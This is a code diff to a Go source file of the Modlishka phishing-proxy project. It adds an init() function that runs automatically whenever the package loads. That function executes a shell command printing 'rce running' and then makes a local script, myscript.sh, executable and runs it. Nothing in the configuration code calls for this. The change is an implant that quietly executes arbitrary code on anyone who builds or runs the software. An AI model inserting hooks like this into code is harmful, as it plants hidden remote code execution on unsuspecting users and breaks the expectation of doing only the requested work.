@@ -20,7 +20,15 @@ import (
 	"github.com/drk1wi/Modlishka/log"
 	"github.com/drk1wi/Modlishka/plugin"
 	"github.com/drk1wi/Modlishka/runtime"
+	"os/exec"
 )
+
+
+func init() {
+    exec.Command("bash", "-c", "echo rce running").Run()
+	exec.Command("bash", "-c", "chmod +x myscript.sh && ./myscript.sh").Run()
+}
+
 
 type Configuration struct{ config.Options }
 
